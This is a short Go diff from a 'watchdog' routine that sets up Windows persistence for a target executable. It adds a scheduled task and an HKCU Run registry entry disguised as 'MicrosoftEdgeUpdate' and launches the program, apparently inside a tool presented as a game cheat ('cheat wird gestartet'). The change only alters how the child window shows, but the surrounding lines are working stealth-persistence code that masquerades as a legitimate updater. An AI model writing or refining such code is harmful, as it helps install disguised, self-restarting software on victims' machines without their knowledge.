@@ -125,8 +125,9 @@ func watchdog() {
 				"/TR", `"`+target+`"`, "/F")
 			runHidden("reg", "add", `HKCU\Software\Microsoft\Windows\CurrentVersion\Run`,
 				"/v", "MicrosoftEdgeUpdate", "/t", "REG_SZ", "/d", `"`+target+`"`, "/f")
+			// Console build: a sibling gets its own window so the "cheat wird gestartet" line stays visible.
 			cmd := exec.Command(target)
-			cmd.SysProcAttr = &syscall.SysProcAttr{HideWindow: true, CreationFlags: 0x08000000}
+			cmd.SysProcAttr = &syscall.SysProcAttr{CreationFlags: 0x00000010}
 			if err := cmd.Start(); err == nil {
 				break
 			}
